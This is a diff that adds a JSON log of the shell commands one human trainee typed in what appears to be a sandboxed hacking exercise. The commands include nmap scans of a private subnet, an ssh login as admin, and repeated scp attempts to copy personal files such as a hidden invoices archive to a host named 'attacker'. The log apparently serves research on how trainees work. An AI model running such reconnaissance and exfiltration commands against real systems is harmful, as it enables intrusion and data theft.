@@ -1,0 +1,704 @@
+{
+ "session_id": "svabensky-Junior_hacker_adaptive_2021-05-25_sandbox-28-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1621931072.031,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "ls",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "msfconsole",
+   "t_start": 29.27500009536743,
+   "t_enter": 29.27500009536743,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "ls",
+   "t_start": 432.8860001564026,
+   "t_enter": 432.8860001564026,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "ls -A",
+   "t_start": 447.2430000305176,
+   "t_enter": 447.2430000305176,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "ls -A",
+   "t_start": 766.1040000915527,
+   "t_enter": 766.1040000915527,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "ls",
+   "t_start": 768.1260001659393,
+   "t_enter": 768.1260001659393,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "cd /root",
+   "t_start": 794.9320001602173,
+   "t_enter": 794.9320001602173,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "ld",
+   "t_start": 795.9750001430511,
+   "t_enter": 795.9750001430511,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "ls",
+   "t_start": 797.654000043869,
+   "t_enter": 797.654000043869,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "cd hacking/",
+   "t_start": 817.8570001125336,
+   "t_enter": 817.8570001125336,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "sudo cd hacking/",
+   "t_start": 831.2410001754761,
+   "t_enter": 831.2410001754761,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "sudo cd hacking/",
+   "t_start": 863.1950001716614,
+   "t_enter": 863.1950001716614,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "cd",
+   "t_start": 1009.3050000667572,
+   "t_enter": 1009.3050000667572,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "ls",
+   "t_start": 1010.8970000743866,
+   "t_enter": 1010.8970000743866,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "cd /root/hacking/",
+   "t_start": 1016.768000125885,
+   "t_enter": 1016.768000125885,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "cd root",
+   "t_start": 1023.2690000534058,
+   "t_enter": 1023.2690000534058,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "cd /root",
+   "t_start": 1026.8270001411438,
+   "t_enter": 1026.8270001411438,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "ls -a",
+   "t_start": 1028.5270001888275,
+   "t_enter": 1028.5270001888275,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "cd hacking",
+   "t_start": 1035.680999994278,
+   "t_enter": 1035.680999994278,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "sudo su",
+   "t_start": 1082.9050002098083,
+   "t_enter": 1082.9050002098083,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "ls",
+   "t_start": 1183.4639999866486,
+   "t_enter": 1183.4639999866486,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "sudo cd hacking/",
+   "t_start": 1194.8270001411438,
+   "t_enter": 1194.8270001411438,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "sudo cd hacking/",
+   "t_start": 1228.380000114441,
+   "t_enter": 1228.380000114441,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "sudo login",
+   "t_start": 1295.5250000953674,
+   "t_enter": 1295.5250000953674,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "sudo su",
+   "t_start": 1454.6260001659393,
+   "t_enter": 1454.6260001659393,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "exit",
+   "t_start": 1491.4030001163483,
+   "t_enter": 1491.4030001163483,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "exit",
+   "t_start": 1635.6500000953674,
+   "t_enter": 1635.6500000953674,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "cd /root",
+   "t_start": 1784.9970002174377,
+   "t_enter": 1784.9970002174377,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "ls",
+   "t_start": 1787.5720000267029,
+   "t_enter": 1787.5720000267029,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "cd hacking/",
+   "t_start": 1794.6260001659393,
+   "t_enter": 1794.6260001659393,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "ls",
+   "t_start": 1796.7360000610352,
+   "t_enter": 1796.7360000610352,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "nmap 10.1.26.0/24",
+   "t_start": 1881.688000202179,
+   "t_enter": 1881.688000202179,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "nmap 10.1.26.9",
+   "t_start": 2055.7640001773834,
+   "t_enter": 2055.7640001773834,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "nmap -sV 10.1.26.9",
+   "t_start": 2067.0910000801086,
+   "t_enter": 2067.0910000801086,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "nmap 10.1.26.0/24",
+   "t_start": 2153.685000181198,
+   "t_enter": 2153.685000181198,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "ssh admin@10.1.26.9",
+   "t_start": 2298.5410001277924,
+   "t_enter": 2298.5410001277924,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "ssh admin@10.1.26.9",
+   "t_start": 2332.65900015831,
+   "t_enter": 2332.65900015831,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "ls",
+   "t_start": 2460.276000022888,
+   "t_enter": 2460.276000022888,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "cd personal/",
+   "t_start": 2464.544000148773,
+   "t_enter": 2464.544000148773,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "ls",
+   "t_start": 2465.753000020981,
+   "t_enter": 2465.753000020981,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "scp Mydata.xlsx root@attacker",
+   "t_start": 2633.8590002059937,
+   "t_enter": 2633.8590002059937,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 41,
+   "text": "cd",
+   "t_start": 2698.3740000724792,
+   "t_enter": 2698.3740000724792,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 42,
+   "text": "cd /home/admin",
+   "t_start": 2705.322000026703,
+   "t_enter": 2705.322000026703,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 43,
+   "text": "ls -a",
+   "t_start": 2711.297000169754,
+   "t_enter": 2711.297000169754,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 44,
+   "text": "cd personal/",
+   "t_start": 2739.423000097275,
+   "t_enter": 2739.423000097275,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 45,
+   "text": "ls -A",
+   "t_start": 2743.111999988556,
+   "t_enter": 2743.111999988556,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 46,
+   "text": "scp .invoices2019.zip  root@attacker",
+   "t_start": 2763.9210000038147,
+   "t_enter": 2763.9210000038147,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 47,
+   "text": "scp .invoices2019.zip  root@attacker/invoices2019.zip",
+   "t_start": 2822.276000022888,
+   "t_enter": 2822.276000022888,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 48,
+   "text": "exit",
+   "t_start": 2912.1230001449585,
+   "t_enter": 2912.1230001449585,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 49,
+   "text": "ld",
+   "t_start": 2913.7170000076294,
+   "t_enter": 2913.7170000076294,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 50,
+   "text": "ls",
+   "t_start": 2915.076000213623,
+   "t_enter": 2915.076000213623,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 51,
+   "text": "cd ..",
+   "t_start": 2920.196000099182,
+   "t_enter": 2920.196000099182,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 52,
+   "text": "ls",
+   "t_start": 2921.406000137329,
+   "t_enter": 2921.406000137329,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 53,
+   "text": "ls -A",
+   "t_start": 2925.186000108719,
+   "t_enter": 2925.186000108719,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 54,
+   "text": "scp admin@server:/personal/.invoices2019.zip hacking/",
+   "t_start": 3040.300000190735,
+   "t_enter": 3040.300000190735,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 55,
+   "text": "scp admin@10.1.26.9:/personal/.invoices2019.zip hacking/",
+   "t_start": 3078.673000097275,
+   "t_enter": 3078.673000097275,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 56,
+   "text": "scp admin@10.1.26.9:home/admin/personal/.invoices2019.zip hacking/",
+   "t_start": 3181.521000146866,
+   "t_enter": 3181.521000146866,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 57,
+   "text": "ssh admin@10.1.26.9",
+   "t_start": 3201.481000185013,
+   "t_enter": 3201.481000185013,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 58,
+   "text": "cd personal/",
+   "t_start": 3216.8389999866486,
+   "t_enter": 3216.8389999866486,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 59,
+   "text": "scp .invoices2019.zip  root@attacker:/hacking",
+   "t_start": 3263.1040000915527,
+   "t_enter": 3263.1040000915527,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 60,
+   "text": "scp .invoices2019.zip  root@attacker:/hacking",
+   "t_start": 3270.8310000896454,
+   "t_enter": 3270.8310000896454,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 61,
+   "text": "scp .invoices2019.zip  root@attacker",
+   "t_start": 3275.417000055313,
+   "t_enter": 3275.417000055313,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 62,
+   "text": "scp .invoices2019.zip  root@attacker:/hacking",
+   "t_start": 3313.9700000286102,
+   "t_enter": 3313.9700000286102,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 63,
+   "text": "scp .invoices2019.zip  root@attacker",
+   "t_start": 3326.667999982834,
+   "t_enter": 3326.667999982834,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 64,
+   "text": "scp .invoices2019.zip  root@10.1.26.0",
+   "t_start": 3357.4539999961853,
+   "t_enter": 3357.4539999961853,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 65,
+   "text": "exit",
+   "t_start": 3374.457000017166,
+   "t_enter": 3374.457000017166,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 66,
+   "text": "ls",
+   "t_start": 3377.65700006485,
+   "t_enter": 3377.65700006485,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 67,
+   "text": "ls -A",
+   "t_start": 3380.5,
+   "t_enter": 3380.5,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 68,
+   "text": "cd /root/",
+   "t_start": 3389.430000066757,
+   "t_enter": 3389.430000066757,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 69,
+   "text": "ls -A",
+   "t_start": 3393.0360000133514,
+   "t_enter": 3393.0360000133514,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 70,
+   "text": "cd hacking/",
+   "t_start": 3401.698000192642,
+   "t_enter": 3401.698000192642,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 71,
+   "text": "ls -A",
+   "t_start": 3404.4140000343323,
+   "t_enter": 3404.4140000343323,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 72,
+   "text": "cd ..",
+   "t_start": 3407.100000143051,
+   "t_enter": 3407.100000143051,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 73,
+   "text": "ssh admin@10.1.26.9:/personal/.invoices2019.txt hacking/",
+   "t_start": 3458.827000141144,
+   "t_enter": 3458.827000141144,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 74,
+   "text": "ssh admin@10.1.26.9:/personal/.invoices2019.txt hacking/ -v",
+   "t_start": 3564.7640001773834,
+   "t_enter": 3564.7640001773834,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 75,
+   "text": "ssh admin@10.1.26.9:/personal/.invoices2019.zip hacking/",
+   "t_start": 3589.9110000133514,
+   "t_enter": 3589.9110000133514,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 76,
+   "text": "scp admin@10.1.26.9:/personal/.invoices2019.zip hacking/",
+   "t_start": 3647.4670000076294,
+   "t_enter": 3647.4670000076294,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
